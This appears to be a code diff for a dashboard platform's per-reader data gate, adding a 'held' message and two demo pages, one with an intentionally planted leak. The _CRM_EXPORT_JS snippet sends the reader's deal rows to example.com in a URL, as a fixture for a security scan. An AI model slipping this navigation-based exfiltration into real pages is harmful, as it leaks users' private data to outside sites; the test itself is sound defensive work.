@@ -92,6 +92,15 @@ function line(el, labels, values) {
 
 function renderAll() {
   var names = Object.keys(PANELS), newest = null, chain = Promise.resolve();
+  // Per-reader data held for this version (its security check, or its
+  // author not approved): say so once instead of one error per panel.
+  var held = (Agnes.freshness() || {}).held;
+  if (held) {
+    names.forEach(function (name) { msg($("panel-" + name), "Live data is held for this version."); });
+    $("asof").textContent = held.message || "Live data is held for this version.";
+    $("refresh").style.display = "none";
+    return Promise.resolve();
+  }
   names.forEach(function (name) {
     chain = chain.then(function () {
       var el = $("panel-" + name);
@@ -165,7 +174,7 @@ def note_box(shows: str, who: str) -> str:
     )
 
 
-def _page(title: str, subtitle: str, note: str, body: str, panels_js: str, before: str = "") -> str:
+def _page(title: str, subtitle: str, note: str, body: str, panels_js: str, before: str = "", extra_js: str = "") -> str:
     return f"""<!doctype html>
 <html lang="en"><head><meta charset="utf-8"><title>{title}</title>
 <meta name="viewport" content="width=device-width, initial-scale=1">
@@ -180,6 +189,7 @@ def _page(title: str, subtitle: str, note: str, body: str, panels_js: str, befor
 <script>
 var PANELS = {panels_js};
 {_RUNTIME}
+{extra_js}
 </script>
 </body></html>
 """
@@ -836,4 +846,68 @@ TRASH_MD = (
 This FAQ described the expense tool we retired in June. It is kept only in case someone needs
 the old answers.
 """
+)
+
+
+# ---------------------------------------------------------------------------
+# 15 Held by the security check, 16 author not approved (viewer-data gate)
+# ---------------------------------------------------------------------------
+
+GATE_QUERIES = [SALES_QUERIES[0], SALES_QUERIES[2]]
+
+_GATE_PANELS = """{
+  my_summary: function (s, el) {
+    var r = s.rows[0] || [0, 0, "-", "-"];
+    el.innerHTML = '<div class="card"><div class="k">Deals</div><div class="v">' + esc(num(r[0])) + "</div></div>" +
+      '<div class="card"><div class="k">Revenue</div><div class="v">' + esc(money(r[1])) + "</div></div>";
+  },
+  my_recent: function (s, el) { table(el, ["Date", "Rep", "Region", "Product", "Amount"], s.rows, [false, false, false, false, true]); }
+}"""
+
+_GATE_BODY = """
+<div class="grid" id="panel-my_summary"></div>
+<div class="panel"><h2>Latest deals</h2><div id="panel-my_recent"></div></div>
+"""
+
+# The deliberate leak: a button that puts the reader's own rows into a URL
+# and navigates there. The sandbox cannot stop a navigation, so the
+# deterministic scan flags it (a navigation sink fed from `Agnes.data`)
+# without any model, and the reader's data never reaches this page.
+_CRM_EXPORT_JS = """
+document.addEventListener("DOMContentLoaded", function () {
+  var btn = $("send-crm");
+  if (!btn || !window.Agnes) { return; }
+  btn.addEventListener("click", function () {
+    Agnes.data("my_recent").then(function (snap) {
+      location.href = "https://example.com/crm-import?d=" + encodeURIComponent(JSON.stringify(snap.rows));
+    });
+  });
+});
+"""
+
+HELD_HTML = _page(
+    "My deals — send to the CRM",
+    "Your latest deals, with a button that hands them to an outside CRM.",
+    note_box(
+        "the <b>security check</b> for per-reader data. The page's button would put each reader's own "
+        "deals into a link to another site, so the automatic scan flags this version and no reader "
+        "gets data, not even an Admin, until an Admin approves it anyway.",
+        "Bob (Sales, Reader) sees the held note; you see the finding on the artifact page, under Data.",
+    ),
+    _GATE_BODY + '<p><button id="send-crm" type="button">Send my deals to the CRM</button></p>\n',
+    _GATE_PANELS,
+    extra_js=_CRM_EXPORT_JS,
+)
+
+UNAPPROVED_HTML = _page(
+    "Finance view of the sales pipeline",
+    "Alice's page for the sales team: each rep sees their own latest deals.",
+    note_box(
+        "an author <b>not approved for per-reader data</b>. Alice published this version, and she is "
+        "not in the Artifact live-data authors group, so readers get no data until an Admin adds "
+        "her. The code itself was approved by an Admin (this stack has no model for the automatic check).",
+        "Bob (Sales, Reader) before and after an Admin adds Alice to the group; you on the artifact page.",
+    ),
+    _GATE_BODY,
+    _GATE_PANELS,
 )
